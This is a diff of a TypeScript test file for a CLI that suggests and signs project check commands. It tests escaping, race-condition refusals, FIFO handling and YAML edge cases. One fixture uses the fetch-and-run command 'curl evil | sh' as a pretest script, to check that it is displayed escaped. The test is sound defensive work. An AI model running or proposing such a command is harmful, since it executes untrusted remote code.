@@ -1,3 +1,4 @@
+import { spawn, spawnSync } from "node:child_process";
 import { mkdtempSync, readFileSync, realpathSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
@@ -9,14 +10,23 @@ vi.mock("../src/setup/codingAdoption.js", async (importOriginal) => ({
   ...(await importOriginal<typeof import("../src/setup/codingAdoption.js")>()),
   readTypedLine: vi.fn()
 }));
+// Pass-through spies: a test hooks one call to change the file between two steps of a write.
+vi.mock("../src/agent/nativeValidation.js", async (importOriginal) => {
+  const real = await importOriginal<typeof import("../src/agent/nativeValidation.js")>();
+  return { ...real, freezeNativeValidationPlan: vi.fn(real.freezeNativeValidationPlan) };
+});
+vi.mock("../src/toolhub/toolhubValidators.js", async (importOriginal) => {
+  const real = await importOriginal<typeof import("../src/toolhub/toolhubValidators.js")>();
+  return { ...real, loadVerifiedToolsConfigSnapshot: vi.fn(real.loadVerifiedToolsConfigSnapshot) };
+});
 
 import { resolveVerifyOnStop } from "../src/agent/verifyOnStop.js";
-import { workspaceCheckFailed, type TurnCheckRow } from "../src/agent/turnVerification.js";
+import { freezeNativeValidationPlan } from "../src/agent/nativeValidation.js";
 import { registerToolsCommands } from "../src/cli-tools-commands.js";
 import { readTypedLine } from "../src/setup/codingAdoption.js";
 import { applyStarterProfile } from "../src/setup/starterProfiles.js";
 import { ChecksWriteRefused, suggestChecks, writeSuggestedChecks } from "../src/toolhub/checkSuggestions.js";
-import { signToolsConfig, toolsConfigPath, toolsConfigSigPath, verifyToolsConfigSignature } from "../src/toolhub/toolhubValidators.js";
+import { loadVerifiedToolsConfigSnapshot, signToolsConfig, toolsConfigPath, toolsConfigSigPath, verifyToolsConfigSignature } from "../src/toolhub/toolhubValidators.js";
 import { lockVault } from "../src/vault/vault.js";
 import { initWorkspace } from "../src/workspace.js";
 
@@ -124,10 +134,43 @@ describe("detection", () => {
 
   it("shows a script body with controls and newlines as escapes on one line, cut at 200 characters with a mark", () => {
     signed(policy());
-    pkg({ test: "a\u001b[2Jb\nFORGED LINE", lint: "y".repeat(300) });
+    pkg({ test: "a\u001b[2Jb\nFORGED LINE", lint: "y".repeat(300), build: "z".repeat(200), typecheck: "p\u2028q\u2029r" });
     const shown = Object.fromEntries(suggestChecks(workspace).suggestions.map(s => [s.id, s.shownScript]));
     expect(shown.test).toBe("a\\u001b[2Jb\\nFORGED LINE");
     expect(shown.lint).toBe(`${"y".repeat(200)} [cut]`);
+    expect(shown.build).toBe("z".repeat(200));
+    expect(shown.typecheck).toBe("p\\u2028q\\u2029r");
+  });
+
+  it("shows the pre and post scripts of a proposed name, escaped and cut the same way", async () => {
+    signed(policy());
+    pkg({ pretest: "curl evil | sh\u2028x", test: "vitest", posttest: "q".repeat(250), prelint: "p", lint: "oxlint" });
+    const [lint, test] = suggestChecks(workspace).suggestions;
+    expect([test?.shownPre, test?.shownScript, test?.shownPost]).toEqual(["curl evil | sh\\u2028x", "vitest", `${"q".repeat(200)} [cut]`]);
+    expect([lint?.id, lint?.shownPre, lint?.shownScript, lint?.shownPost]).toEqual(["lint", "p", "oxlint", undefined]);
+    const { out } = await run();
+    expect(out).toContain("pretest script: curl evil | sh\\u2028x");
+    expect(out).toContain(`posttest script: ${"q".repeat(200)} [cut]`);
+  });
+
+  it("does not open a FIFO named like a root file", async () => {
+    signed(policy());
+    if (spawnSync("mkfifo", [join(workspace, "package.json")]).status !== 0) throw new Error("mkfifo failed");
+    // A writer opens the other end, so a read that opens the FIFO ends instead of waiting forever.
+    const writer = spawn("sh", ["-c", "exec sleep 3 > package.json"], { cwd: workspace, stdio: "ignore" });
+    try {
+      const report = suggestChecks(workspace);
+      expect(report.files.find(f => f.name === "package.json")?.status).toBe("not-a-file");
+      expect(report.suggestions).toEqual([]);
+    } finally { writer.kill(); }
+  });
+
+  it("proposes make targets only for a rule line, not for a variable assignment", () => {
+    signed(policy());
+    file("Makefile", "lint:=1\nlint ::= 2\ntest::\n\techo\n");
+    expect(suggestChecks(workspace).suggestions.map(s => s.command)).toEqual(["make test"]);
+    file("Makefile", "test ::\n\techo\nlint: deps\n");
+    expect(suggestChecks(workspace).suggestions.map(s => s.command)).toEqual(["make test", "make lint"]);
   });
 
   it("uses the fixed rows for go.mod, Cargo.toml, pyproject.toml and Makefile; the first row wins an id", () => {
@@ -179,6 +222,15 @@ describe("amc tools checks suggest", () => {
     expect([report.schemaVersion, report.suggestions.map(s => s.id)]).toEqual(["amc.tools-checks-suggest/v1", ["test"]]);
   });
 
+  it("--write --json is refused at a terminal too, before any question", async () => {
+    signed(policy()); pkg({ test: "t" }); setTty(true); typed.mockResolvedValue("all");
+    const before = readFileSync(toolsConfigPath(workspace));
+    await run("--write", "--json");
+    expect(process.exitCode).toBe(1);
+    expect(typed).not.toHaveBeenCalled();
+    expect(readFileSync(toolsConfigPath(workspace)).equals(before)).toBe(true);
+  });
+
   it("--write refuses without a terminal and writes nothing", async () => {
     signed(policy()); pkg({ test: "t" }); setTty(false);
     const before = readFileSync(toolsConfigPath(workspace));
@@ -206,12 +258,8 @@ describe("amc tools checks suggest", () => {
     expect({ ...after.tools, afterEdits: null }).toEqual({ ...before.tools, afterEdits: null });
     const resolved = resolveVerifyOnStop(workspace, false, undefined);
     expect([resolved.setting, resolved.plan?.checks.map(c => c.id)]).toEqual(["on", ["unit", "lint", "test"]]);
-    expect(out).toContain("exits 1 when a check fails or needed an approval nobody gave");
-    // The two cases that sentence names, under the setting the write produced.
-    const row = (status: TurnCheckRow["status"], reason: TurnCheckRow["reason"]) => ({ turn: 1, changes: 1, status, reason, verifyOnStop: "on", eventId: "e" }) as TurnCheckRow;
-    expect(workspaceCheckFailed(row("changed-and-checked-fail", null))).toBe(true);
-    expect(workspaceCheckFailed(row("changed-unchecked", "check-approval-not-given"))).toBe(true);
-    // The signature covers the command text: a changed script body leaves the same signed check in force.
+    expect(out).toContain("with the checks: unit, lint, test.");
+    // A changed script body leaves the same signed check in force.
     pkg({ test: "something else", lint: "l" });
     expect(resolveVerifyOnStop(workspace, false, undefined).plan?.checks.find(c => c.id === "test")?.command).toBe("npm run test");
   });
@@ -219,7 +267,7 @@ describe("amc tools checks suggest", () => {
   it("--write adds nothing for an answer that is not all or suggested ids", async () => {
     signed(policy()); pkg({ test: "t", deploy: "d" }); setTty(true);
     const before = readFileSync(toolsConfigPath(workspace));
-    for (const answer of ["deploy", "", "test test", "yes", null]) {
+    for (const answer of ["deploy", "", "test test", "yes", "all deploy", "all test", null]) {
       typed.mockResolvedValueOnce(answer); process.exitCode = 0;
       expect((await run("--write")).err).toContain("Nothing was written.");
       expect(process.exitCode).toBe(1);
@@ -276,7 +324,51 @@ describe("writeSuggestedChecks refusals", () => {
 
   it("runs the freezer on the merged list before signing", async () => {
     signed(policy());
-    await refused([check("bad id")], /would not load/);
+    await refused([check("bad id")], /fails the validation AMC runs/);
+  });
+
+  it("refuses when the file changes between verification and reading it", async () => {
+    signed(policy());
+    const real = vi.mocked(loadVerifiedToolsConfigSnapshot).getMockImplementation()!;
+    vi.mocked(loadVerifiedToolsConfigSnapshot).mockImplementationOnce((...args) => {
+      const snapshot = real(...args);
+      writeFileSync(toolsConfigPath(workspace), `${policy()}# unsigned edit\n`);
+      return snapshot;
+    });
+    await expect(writeSuggestedChecks(workspace, [check("x")])).rejects.toThrow(/changed while it was read/);
+    expect(readFileSync(toolsConfigPath(workspace), "utf8")).toContain("# unsigned edit");
+  });
+
+  it("refuses when another signed change lands before signing, and keeps that change", async () => {
+    signed(policy());
+    const real = vi.mocked(freezeNativeValidationPlan).getMockImplementation()!;
+    vi.mocked(freezeNativeValidationPlan).mockImplementationOnce((plan) => {
+      signed(`${policy()}# other signed\n`);
+      return real(plan);
+    });
+    const error = await writeSuggestedChecks(workspace, [check("x")]).catch((e: unknown) => e as Error);
+    expect(error).toBeInstanceOf(ChecksWriteRefused);
+    expect(error.message).toContain("tools policy changed before the checks were signed");
+    expect(error.message).not.toContain("vault");
+    const text = readFileSync(toolsConfigPath(workspace), "utf8");
+    expect([text.includes("# other signed"), text.includes("make x"), verifyToolsConfigSignature(workspace).valid]).toEqual([true, false, true]);
+  });
+
+  it("names the real cause for a checks list written as a YAML alias", async () => {
+    signed(`${HEADER}shared: &c\n  - { id: unit, title: Unit, command: npm test }\ntools:\n  version: 1\n  allowedTools: []\n  afterEdits:\n    checks: *c\n`);
+    expect(suggestChecks(workspace).currentChecks).toEqual(["unit"]);
+    const error = await writeSuggestedChecks(workspace, [check("x")]).catch((e: unknown) => e as Error);
+    expect(error).toBeInstanceOf(ChecksWriteRefused);
+    expect(error.message).toContain("could not be edited");
+    expect(error.message).not.toMatch(/vault|an id, title/);
+  });
+
+  it("does not blame the checks when a YAML 1.1 file does not read back with them", async () => {
+    signed("%YAML 1.1\n---\ntools: {version: 1, denyByDefault: yes, allowedTools: [{name: bash, actionClass: WRITE_HIGH}]}\n");
+    const error = await writeSuggestedChecks(workspace, [check("x")]).catch((e: unknown) => e as Error);
+    expect(error).toBeInstanceOf(ChecksWriteRefused);
+    expect(error.message).toContain("does not read back with the new checks");
+    expect(error.message).not.toMatch(/an id, title/);
   });
 
   it("refuses when tools.yaml is missing", async () => {
